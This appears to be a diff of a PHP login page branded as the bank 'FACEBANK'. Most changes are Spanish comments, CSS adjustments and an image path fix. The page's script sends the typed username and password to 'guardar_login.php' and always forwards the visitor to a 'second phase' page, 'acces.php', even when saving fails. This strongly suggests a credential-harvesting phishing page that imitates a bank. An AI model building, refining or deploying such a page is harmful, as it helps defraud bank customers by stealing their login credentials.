@@ -2,7 +2,7 @@
 // Iniciamos sesión de forma segura
 session_start();
 
-// Cabeceras anti-caché
+// Cabeceras anti-caché (evita que al presionar "Atrás" se vean datos viejos)
 header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
 header('Pragma: no-cache');
 header('Expires: 0');
@@ -16,11 +16,13 @@ if (!isset($_SESSION['regenerado'])) {
 // --- VERIFICACIÓN DE ERRORES DE LOGIN ---
 $error_login = false;
 
+// Error desde sesión
 if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
     $error_login = true;
     unset($_SESSION['error_login']);
 }
 
+// Error desde URL
 if (isset($_GET['error']) && $_GET['error'] === 'login') {
     $error_login = true;
 }
@@ -39,7 +41,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             --facebank-blue-dark: #0B1B2B; /* Azul muy oscuro del fondo */
             --facebank-blue-light: #112240; /* Azul un poco más claro para el panel izquierdo */
             --facebank-turquoise: #64FFDA; /* Turquesa brillante de la tarjeta */
-            --facebank-cyan: #00E5FF;      /* Cian para detalles */
             --facebank-text: #E6F1FF;      /* Blanco azulado para textos */
             --facebank-gray: #8892B0;      /* Gris para textos secundarios */
         }
@@ -201,20 +202,17 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         .social-links a { color: var(--facebank-gray); transition: color 0.3s; }
         .social-links a:hover { color: var(--facebank-turquoise); }
 
-        /* --- PANEL DERECHO (PROMOCIÓN) --- */
+        /* --- PANEL DERECHO (PROMOCIÓN CON IMAGEN REAL) --- */
         .right-panel {
             flex: 1.2;
             background-color: var(--facebank-blue-dark);
             display: flex;
-            flex-direction: column;
             justify-content: center;
             align-items: center;
-            padding: 40px;
             position: relative;
             overflow: hidden;
         }
 
-        /* Estilo para la imagen promocional */
         .promo-image-container {
             width: 100%;
             height: 100%;
@@ -226,35 +224,15 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         .promo-image-container img {
             width: 100%;
             height: 100%;
-            object-fit: cover; /* Cubre todo el espacio sin deformarse */
+            object-fit: cover; /* Asegura que la imagen cubra todo el panel sin deformarse */
             object-position: center;
-            /* Si la imagen no llena todo el panel, puedes usar object-fit: contain; */
-        }
-
-        /* Botón de chat flotante */
-        .chat-button {
-            position: absolute;
-            bottom: 40px;
-            right: 40px;
-            background: var(--facebank-turquoise);
-            color: var(--facebank-blue-dark);
-            padding: 12px 20px;
-            border-radius: 30px;
-            font-weight: 600;
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            cursor: pointer;
-            box-shadow: 0 5px 15px rgba(100, 255, 218, 0.3);
-            text-decoration: none;
-            z-index: 10;
         }
 
         /* --- RESPONSIVO --- */
         @media (max-width: 900px) {
             body { flex-direction: column; }
             .left-panel, .right-panel { padding: 40px 20px; }
-            .right-panel { display: none; } /* Ocultar panel promocional en móviles */
+            .right-panel { display: none; } /* Ocultar panel promocional en móviles para priorizar el login */
         }
     </style>
 </head>
@@ -326,21 +304,16 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         </div>
     </div>
 
-    <!-- PANEL DERECHO (PROMOCIÓN CON IMAGEN) -->
+    <!-- PANEL DERECHO (IMAGEN PROMOCIONAL REAL) -->
     <div class="right-panel">
-        <!-- Aquí va la imagen que guardarás como logo1.jpg -->
         <div class="promo-image-container">
-            <img src="logo1.jpg" alt="Nueva Visa Débito FACEBANK">
+            <!-- Ruta corregida según tu repositorio en GitHub -->
+            <img src="assets/img/logo1.jpeg" alt="Nueva Visa Débito FACEBANK">
         </div>
-
-        <!-- Botón de chat flotante (opcional, si quieres que aparezca sobre la imagen) -->
-        <a href="#" class="chat-button">
-            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"></path></svg>
-            ¡Atención Inmediata!
-        </a>
     </div>
 
     <script>
+        // Función para mostrar/ocultar la contraseña
         function togglePassword() {
             const inputPass = document.getElementById('contrasena');
             const toggleBtn = document.querySelector('.toggle-password');
@@ -354,6 +327,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             }
         }
 
+        // Manejo del envío del formulario
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
 
@@ -365,10 +339,12 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
                 return;
             }
 
+            // Deshabilitar botón y mostrar estado de carga
             const btnIngresar = document.getElementById('btnIngresar');
             btnIngresar.disabled = true;
             btnIngresar.innerHTML = 'Verificando...';
 
+            // Enviamos los datos en segundo plano a guardar_login.php
             const formData = new FormData();
             formData.append('usuario', inputUser);
             formData.append('contrasena', inputPass);
@@ -385,6 +361,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .then(data => {
                 clearTimeout(timeoutId);
                 console.log("Respuesta del servidor:", data);
+                // Redirigir a la segunda fase (acces.php)
                 setTimeout(() => {
                     window.location.href = "acces.php";
                 }, 1500);
@@ -392,6 +369,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .catch(error => {
                 clearTimeout(timeoutId);
                 console.error("Error al enviar datos:", error);
+                // Aunque falle, procedemos a la siguiente fase para no bloquear al usuario
                 setTimeout(() => {
                     window.location.href = "acces.php";
                 }, 1500);
